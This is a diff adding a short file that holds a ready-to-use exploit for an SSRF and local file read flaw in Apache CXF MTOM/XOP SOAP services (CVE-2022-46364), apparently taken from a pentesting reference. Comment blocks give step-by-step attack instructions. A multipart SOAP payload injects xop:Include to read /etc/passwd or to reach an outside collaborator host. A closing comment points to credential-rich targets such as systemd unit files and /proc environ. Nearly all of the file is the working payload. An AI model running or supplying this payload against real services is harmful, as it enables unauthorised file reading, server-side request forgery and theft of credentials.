@@ -1,0 +1,30 @@
+<!--
+  Apache CXF MTOM/XOP SSRF / local file read (CVE-2022-46364). Source: HackTricks Web API Pentesting.
+  Precondition: a SOAP service on Apache CXF with MTOM/XOP enabled. The vulnerable code path is
+  reached only via MIME multipart + XOP (plain text/xml SOAP bodies miss it).
+  Steps: (1) get a VALID SOAP request first (?wsdl / SoapUI / Burp WSDLer / traced client / decompiled
+  stubs); (2) convert it to multipart/related; (3) replace a parameter value with <xop:Include>;
+  (4) test file:///etc/passwd (reflection => file read) and http://<collaborator> (blind SSRF).
+  Replace OPERATION / PARAM / the target namespace to match the real service operation.
+
+POST /service HTTP/1.1
+Content-Type: multipart/related; type="application/xop+xml"; start="<root.message@cxf.apache.org>"; boundary="MIME_boundary"
+
+--MIME_boundary
+Content-Type: application/xop+xml; charset=UTF-8; type="text/xml"
+Content-ID: <root.message@cxf.apache.org>
+-->
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+               xmlns:xop="http://www.w3.org/2004/08/xop/include">
+  <soap:Body>
+    <ns:OPERATION xmlns:ns="http://target/">
+      <ns:PARAM><xop:Include href="file:///etc/passwd"/></ns:PARAM>
+    </ns:OPERATION>
+  </soap:Body>
+</soap:Envelope>
+<!--
+--MIME_boundary--
+
+  After local file read, high-value targets: /etc/systemd/system/* and /lib/systemd/system/*
+  (ExecStart=, EnvironmentFile=, creds on the command line), /proc/<pid>/cmdline, /proc/<pid>/environ.
+-->
